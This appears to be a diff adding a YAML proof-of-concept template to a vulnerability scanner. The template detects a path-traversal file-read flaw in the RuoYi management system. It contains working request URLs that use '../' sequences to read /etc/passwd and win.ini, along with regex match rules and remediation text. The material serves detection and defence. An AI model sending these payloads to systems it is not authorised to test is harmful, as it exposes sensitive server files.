@@ -1,0 +1,87 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2281
+CVEId: CNVD-2021-01931
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /common/download/resource?resource=/profile/../../../../etc/passwd
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第1步：来源 POC 原始请求（匹配语义原样保留）
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /common/download/resource?resource=/profile/../../../../Windows/win.ini
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第2步：来源 POC 原始请求（匹配语义原样保留）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: regex
+    ResponseIndex: 1
+    Target: body
+    Condition: match
+    Content: root:.*:0:0
+    Logic: ""
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains_all
+    Content: |-
+      bit app support
+      fonts
+      extensions
+    Logic: or
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: "8.6"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - lfi
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Ruoyi Management System - Local File Inclusion
+    Description: |-
+      The Ruoyi Management System contains a local file inclusion vulnerability that allows attackers to retrieve arbitrary files from the operating system.
+      判定依据：响应体匹配正则（root:.*:0:0）；响应体包含 bit app support/fonts/extensions（沿用来源 POC 的匹配语义）。
+      特征随目标版本/部署变化时可能漏报；命中后建议人工复核确认。
+    Solution: 升级到官方修复版本；对相关接口增加鉴权与参数校验；命中后按漏洞类型处置。
+    AffectedProducts: Ruoyi Management System - Local File Inclusion
+  en:
+    Name: Ruoyi Management System - Local File Inclusion
+    Description: |-
+      The Ruoyi Management System contains a local file inclusion vulnerability that allows attackers to retrieve arbitrary files from the operating system.
+      Judged with the source POC match semantics: response matches /root:.*:0:0/ and response contains "bit app support/fonts/extensions".
+      Misses when the response signature changes by version; review after a hit.
+    Solution: Upgrade to the official fixed version; add authentication and parameter validation; remediate by vulnerability type after a hit.
+    AffectedProducts: Ruoyi
+PocType: yaml
+AddTime: 2026-10-02T00:00:00+08:00
+References: https://disk.scan.cm/All_wiki/%E4%BD%A9%E5%A5%87PeiQi-WIKI-POC-2021-7-20%E6%BC%8F%E6%B4%9E%E5%BA%93/PeiQi_Wiki/Web%E5%BA%94%E7%94%A8%E6%BC%8F%E6%B4%9E/%E8%8B%A5%E4%BE%9D%E7%AE%A1%E7%90%86%E7%B3%BB%E7%BB%9F/%E8%8B%A5%E4%BE%9D%E7%AE%A1%E7%90%86%E7%B3%BB%E7%BB%9F%20%E5%90%8E%E5%8F%B0%E4%BB%BB%E6%84%8F%E6%96%87%E4%BB%B6%E8%AF%BB%E5%8F%96%20CNVD-2021-01931.md?hash=zE0KEPGJ
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
